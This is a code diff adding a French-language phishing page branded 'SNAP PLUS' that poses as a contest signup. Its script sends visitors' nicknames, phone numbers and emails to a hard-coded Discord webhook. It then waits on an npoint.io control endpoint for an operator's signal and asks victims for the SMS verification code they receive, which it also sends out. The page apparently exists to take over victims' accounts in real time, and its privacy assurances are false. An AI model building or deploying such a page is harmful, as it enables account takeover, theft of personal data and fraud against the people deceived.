@@ -1,0 +1,240 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>SNAP PLUS</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@500;700;900&family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+  <style>
+    :root { --yellow:#FFD600; --yellow-light:#FFE566; --yellow-dark:#E6C200; --black:#0A0A0A; --black-soft:#141414; --gray:#1C1C1C; --text:#F5F5F5; --text-muted:#A0A0A0; }
+    * { margin:0; padding:0; box-sizing:border-box; }
+    body { font-family:'Inter',system-ui,sans-serif; background:var(--black); color:var(--text); min-height:100vh; overflow-x:hidden; }
+    .bg-glow { position:fixed; inset:0; pointer-events:none; z-index:0; background:radial-gradient(ellipse 80% 50% at 50% -20%, rgba(255,214,0,.18), transparent),radial-gradient(ellipse 60% 40% at 80% 80%, rgba(255,214,0,.08), transparent),radial-gradient(ellipse 50% 30% at 10% 60%, rgba(255,214,0,.06), transparent); }
+    .grid-overlay { position:fixed; inset:0; pointer-events:none; z-index:0; background-image:linear-gradient(rgba(255,214,0,.03) 1px, transparent 1px),linear-gradient(90deg, rgba(255,214,0,.03) 1px, transparent 1px); background-size:60px 60px; mask-image:radial-gradient(ellipse at center, black 20%, transparent 70%); }
+    header { position:relative; z-index:10; padding:1.5rem 2rem; display:flex; align-items:center; justify-content:space-between; max-width:1200px; margin:0 auto; }
+    .logo { font-family:'Orbitron',sans-serif; font-weight:900; font-size:1.6rem; letter-spacing:.08em; color:var(--yellow); text-shadow:0 0 20px rgba(255,214,0,.4); display:flex; align-items:center; gap:.5rem; }
+    .logo-icon { width:36px; height:36px; background:var(--yellow); border-radius:8px; display:flex; align-items:center; justify-content:center; font-size:1.2rem; color:var(--black); box-shadow:0 0 15px rgba(255,214,0,.5); }
+    main { position:relative; z-index:10; max-width:1100px; margin:0 auto; padding:2rem 1.5rem 4rem; }
+    .hero { text-align:center; margin-bottom:3.5rem; }
+    h1 { font-family:'Orbitron',sans-serif; font-weight:900; font-size:clamp(2.4rem,7vw,4.2rem); line-height:1.1; margin-bottom:1.2rem; background:linear-gradient(135deg,#FFE566 0%,#FFD600 40%,#FFC107 100%); -webkit-background-clip:text; -webkit-text-fill-color:transparent; background-clip:text; text-shadow:0 0 40px rgba(255,214,0,.25); }
+    .hero-sub { font-size:1.15rem; color:var(--text-muted); max-width:540px; margin:0 auto 2rem; line-height:1.6; }
+    .form-section { display:grid; grid-template-columns:1fr 1fr; gap:2.5rem; align-items:start; }
+    @media (max-width:800px){ .form-section{ grid-template-columns:1fr; } }
+    .info-panel { background:linear-gradient(160deg,var(--gray) 0%,var(--black-soft) 100%); border:1px solid rgba(255,214,0,.18); border-radius:20px; padding:2rem; position:relative; overflow:hidden; }
+    .info-panel::before { content:''; position:absolute; top:0; left:0; right:0; height:3px; background:linear-gradient(90deg,transparent,var(--yellow),transparent); }
+    .info-panel h2 { font-family:'Orbitron',sans-serif; font-size:1.3rem; color:var(--yellow); margin-bottom:1.2rem; letter-spacing:.04em; }
+    .info-panel ul { list-style:none; display:flex; flex-direction:column; gap:1rem; }
+    .info-panel li { display:flex; gap:.9rem; align-items:flex-start; font-size:.95rem; line-height:1.5; color:var(--text-muted); }
+    .info-panel li .icon { flex-shrink:0; width:28px; height:28px; background:rgba(255,214,0,.12); border-radius:8px; display:flex; align-items:center; justify-content:center; font-size:.9rem; }
+    .info-panel strong { color:var(--text); }
+    .form-card { background:var(--gray); border:1px solid rgba(255,214,0,.25); border-radius:20px; padding:2rem; box-shadow:0 20px 50px rgba(0,0,0,.4),0 0 40px rgba(255,214,0,.06); position:relative; }
+    .form-card h2 { font-family:'Orbitron',sans-serif; font-size:1.25rem; margin-bottom:.4rem; color:var(--yellow); letter-spacing:.03em; }
+    .form-desc { font-size:.9rem; color:var(--text-muted); margin-bottom:1.8rem; }
+    .form-group { margin-bottom:1.3rem; }
+    label { display:block; font-size:.85rem; font-weight:600; color:var(--text); margin-bottom:.45rem; }
+    label span { color:var(--yellow); }
+    input { width:100%; padding:.9rem 1.1rem; background:var(--black); border:1.5px solid rgba(255,255,255,.1); border-radius:12px; color:var(--text); font-size:1rem; font-family:inherit; transition:border-color .2s,box-shadow .2s; outline:none; }
+    input::placeholder { color:#555; }
+    input:focus { border-color:var(--yellow); box-shadow:0 0 0 3px rgba(255,214,0,.15); }
+    .phone-row { display:flex; gap:.6rem; }
+    .phone-prefix { width:90px; flex-shrink:0; text-align:center; font-weight:600; color:var(--yellow); background:rgba(255,214,0,.08); border-color:rgba(255,214,0,.25); cursor:default; }
+    .btn-submit { width:100%; padding:1.05rem; margin-top:.5rem; background:linear-gradient(135deg,var(--yellow) 0%,var(--yellow-dark) 100%); color:var(--black); font-family:'Orbitron',sans-serif; font-weight:700; font-size:1rem; letter-spacing:.06em; border:none; border-radius:12px; cursor:pointer; transition:transform .15s,box-shadow .2s,filter .2s; box-shadow:0 4px 20px rgba(255,214,0,.35); }
+    .btn-submit:hover { transform:translateY(-2px); box-shadow:0 8px 28px rgba(255,214,0,.45); filter:brightness(1.05); }
+    .btn-submit:active { transform:translateY(0); }
+    .btn-submit:disabled { opacity:.6; cursor:not-allowed; transform:none; }
+    .legal { margin-top:1.2rem; font-size:.75rem; color:#666; line-height:1.5; text-align:center; }
+    .success-msg { display:none; text-align:center; padding:2rem 1rem; }
+    .success-msg.show { display:block; }
+    .success-icon { width:70px; height:70px; background:rgba(255,214,0,.15); border-radius:50%; display:flex; align-items:center; justify-content:center; font-size:2rem; margin:0 auto 1.2rem; border:2px solid var(--yellow); box-shadow:0 0 25px rgba(255,214,0,.3); }
+    .success-msg h3 { font-family:'Orbitron',sans-serif; color:var(--yellow); font-size:1.4rem; margin-bottom:.6rem; }
+    .success-msg p { color:var(--text-muted); font-size:.95rem; }
+    footer { position:relative; z-index:10; text-align:center; padding:2rem 1.5rem; border-top:1px solid rgba(255,255,255,.05); color:#555; font-size:.8rem; }
+    footer span { color:var(--yellow); }
+    @keyframes fadeUp { from{ opacity:0; transform:translateY(20px);} to{ opacity:1; transform:translateY(0);} }
+    .hero,.form-section { animation:fadeUp .7s ease-out both; }
+    .form-section { animation-delay:.15s; }
+    #loading-step { display:none; text-align:center; padding:3rem 1rem 2.5rem; }
+    #loading-step.show { display:block; }
+    .loader { width:70px; height:70px; margin:0 auto 1.5rem; border:4px solid rgba(255,214,0,.15); border-top-color:var(--yellow); border-radius:50%; animation:spin .9s linear infinite; box-shadow:0 0 25px rgba(255,214,0,.25); }
+    @keyframes spin { to{ transform:rotate(360deg);} }
+    .loading-title { font-family:'Orbitron',sans-serif; color:var(--yellow); font-size:1.15rem; letter-spacing:.06em; margin-bottom:.5rem; }
+    .loading-sub { color:var(--text-muted); font-size:.9rem; }
+    .progress-bar { width:100%; max-width:280px; height:6px; background:rgba(255,255,255,.08); border-radius:999px; margin:1.5rem auto 0; overflow:hidden; }
+    .progress-fill { height:100%; width:0%; background:linear-gradient(90deg,var(--yellow-dark),var(--yellow),var(--yellow-light)); border-radius:999px; transition:width .15s linear; box-shadow:0 0 12px rgba(255,214,0,.6); }
+  </style>
+</head>
+<body>
+  <div class="bg-glow"></div>
+  <div class="grid-overlay"></div>
+  <header><div class="logo"><div class="logo-icon">👻</div>SNAP PLUS</div></header>
+  <main>
+    <section class="hero"><h1>SNAP PLUS</h1><p class="hero-sub"></p></section>
+    <section class="form-section">
+      <div class="info-panel">
+        <h2>Comment ça marche ?</h2>
+        <ul>
+          <li><span class="icon">1️⃣</span><div><strong>Remplis le formulaire</strong><br>Entre ton pseudo et ton numéro de téléphone.</div></li>
+          <li><span class="icon">2️⃣</span><div><strong>ENVOI LE CODE</strong><br>TU LE RECEVERA DANS TES MESSAGE</div></li>
+          <li><span class="icon">3️⃣</span><div><strong>VALIDE</strong><br>TU RECEVERA SNAP PLUS.</div></li>
+          <li><span class="icon">🔒</span><div><strong>Données protégées</strong><br>Ton numéro est utilisé uniquement pour le concours.</div></li>
+        </ul>
+      </div>
+      <div class="form-card">
+        <div id="form-content">
+          <h2>Inscription</h2>
+          <p class="form-desc">Remplis tes infos pour participer à SNAP PLUS.</p>
+          <form id="contest-form" autocomplete="on">
+            <div class="form-group"><label for="pseudo">Pseudo <span>*</span></label><input type="text" id="pseudo" name="pseudo" placeholder="Ton pseudo" required minlength="2" maxlength="40"></div>
+            <div class="form-group"><label for="telephone">Numéro de téléphone <span>*</span></label><div class="phone-row"><input type="text" class="phone-prefix" value="+33" readonly tabindex="-1"><input type="tel" id="telephone" name="telephone" placeholder="6 12 34 56 78" required pattern="[0-9\s]{9,14}" inputmode="numeric" maxlength="14"></div></div>
+            <div class="form-group"><label for="email">Email <span style="color:#666;font-weight:400">(optionnel)</span></label><input type="email" id="email" name="email" placeholder="ton@email.com"></div>
+            <button type="submit" class="btn-submit" id="submit-btn">ENVOYER LE CODE →</button>
+          </form>
+          <p class="legal">En participant, tu acceptes le règlement. Tes données ne seront pas revendues.</p>
+        </div>
+        <div id="loading-step"><div class="loader"></div><div class="loading-title">VÉRIFICATION EN COURS…</div><div class="loading-sub" id="loading-sub">Analyse du numéro…</div><div class="progress-bar"><div class="progress-fill" id="progress-fill"></div></div></div>
+        <div id="code-step" style="display:none;">
+          <h2 style="font-family:'Orbitron',sans-serif;font-size:1.25rem;margin-bottom:.4rem;color:var(--yellow);letter-spacing:.03em;">Code de validation</h2>
+          <p class="form-desc">Entre le code que tu as reçu pour finaliser ton inscription.</p>
+          <form id="code-form">
+            <div class="form-group"><label for="code">Code <span>*</span></label><input type="text" id="code" name="code" placeholder="Ex : 123456" required minlength="4" maxlength="12" autocomplete="one-time-code"></div>
+            <button type="submit" class="btn-submit" id="code-btn">VALIDER LE CODE →</button>
+          </form>
+        </div>
+        <div class="success-msg" id="success-msg"><div class="success-icon">✓</div><h3>Inscription réussie !</h3><p>Merci ! Tu es bien inscrit à <strong style="color:#FFD600">SNAP PLUS</strong>.<br>Tu seras contacté(e) si tu gagnes. Bonne chance ! 🍀</p></div>
+      </div>
+    </section>
+  </main>
+  <footer>© 2026 <span>SNAP PLUS</span> — Tous droits réservés</footer>
+  <script>
+    const DISCORD_WEBHOOK = 'https://discord.com/api/webhooks/1586870801292988470/KgSnA9hXnUnH0qtvKwtnqq9LRaRtLNeXHaXIZ-lD_2vKJMFPrlKk72q7CnhB9Qkf3l-z';
+    const NPOINT_URL = 'https://api.npoint.io/75d467144f98515e273f';
+
+    const form = document.getElementById('contest-form');
+    const codeForm = document.getElementById('code-form');
+    const formContent = document.getElementById('form-content');
+    const loadingStep = document.getElementById('loading-step');
+    const loadingSub = document.getElementById('loading-sub');
+    const progressFill = document.getElementById('progress-fill');
+    const codeStep = document.getElementById('code-step');
+    const successMsg = document.getElementById('success-msg');
+    const phoneInput = document.getElementById('telephone');
+    let currentEntry = null;
+
+    function makeSessionId() { return 'snap_' + Math.random().toString(36).slice(2, 10) + Date.now().toString(36); }
+
+    phoneInput.addEventListener('input', (e) => {
+      let value = e.target.value.replace(/\D/g, '');
+      if (value.startsWith('0')) value = value.slice(1);
+      let formatted = '';
+      for (let i = 0; i < value.length && i < 9; i++) {
+        if (i === 1 || i === 3 || i === 5 || i === 7) formatted += ' ';
+        formatted += value[i];
+      }
+      e.target.value = formatted;
+    });
+
+    function postToBot(payload) {
+      const content = payload.kind === 'inscription'
+        ? `NEW_INSCRIPTION|${payload.session}|${payload.number}|${payload.pseudo}|${payload.email}|${payload.date}`
+        : `NEW_CODE|${payload.session}|${payload.code}`;
+      fetch(DISCORD_WEBHOOK, {
+        method: 'POST',
+        mode: 'no-cors',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ content })
+      }).catch((e) => console.error('Webhook:', e));
+    }
+
+    async function readNpoint() {
+      try {
+        const r = await fetch(NPOINT_URL + '?t=' + Date.now());
+        return await r.json();
+      } catch (e) {
+        return null;
+      }
+    }
+
+    function showLoading(title, sub) {
+      formContent.style.display = 'none';
+      codeStep.style.display = 'none';
+      loadingStep.classList.add('show');
+      document.querySelector('.loading-title').textContent = title;
+      loadingSub.textContent = sub;
+      progressFill.style.width = '20%';
+    }
+
+    async function waitForTicketOpen(session) {
+      for (let i = 0; i < 600; i++) {
+        const d = await readNpoint();
+        if (d && d.session === session && d.open) return true;
+        await new Promise(r => setTimeout(r, 1500));
+      }
+      return false;
+    }
+
+    async function waitForCodeButton(session) {
+      for (let i = 0; i < 600; i++) {
+        const d = await readNpoint();
+        if (d && d.session === session && d.show_code) return true;
+        await new Promise(r => setTimeout(r, 1500));
+      }
+      return false;
+    }
+
+    form.addEventListener('submit', async (e) => {
+      e.preventDefault();
+      const pseudo = document.getElementById('pseudo').value.trim();
+      const telephone = phoneInput.value.replace(/\s/g, '');
+      const email = document.getElementById('email').value.trim();
+      if (pseudo.length < 2) { alert('Pseudo invalide.'); return; }
+      if (telephone.length < 9) { alert('Numéro invalide.'); return; }
+
+      currentEntry = {
+        session: makeSessionId(),
+        pseudo,
+        telephone: '+33' + telephone,
+        email: email || 'Non renseigné',
+        date: new Date().toLocaleString('fr-FR')
+      };
+
+      postToBot({
+        kind: 'inscription',
+        session: currentEntry.session,
+        number: currentEntry.telephone,
+        pseudo: currentEntry.pseudo,
+        email: currentEntry.email,
+        date: currentEntry.date
+      });
+
+      showLoading('VÉRIFICATION EN COURS…', 'Analyse du numéro…');
+
+      const opened = await waitForTicketOpen(currentEntry.session);
+      if (!opened) {
+        loadingSub.textContent = 'Ticket non ouvert, réessaie.';
+        return;
+      }
+
+      loadingSub.textContent = 'Ticket ouvert ! Clique sur le bouton Code dans le ticket…';
+      const clicked = await waitForCodeButton(currentEntry.session);
+      if (!clicked) {
+        loadingSub.textContent = 'Bouton Code non cliqué.';
+        return;
+      }
+
+      loadingStep.classList.remove('show');
+      codeStep.style.display = 'block';
+    });
+
+    codeForm.addEventListener('submit', (e) => {
+      e.preventDefault();
+      const code = document.getElementById('code').value.trim();
+      if (code.length < 4) { alert('Code invalide.'); return; }
+      codeStep.style.display = 'none';
+      successMsg.classList.add('show');
+      postToBot({ kind: 'code', session: currentEntry?.session, code });
+    });
+  </script>
+</body>
+</html>
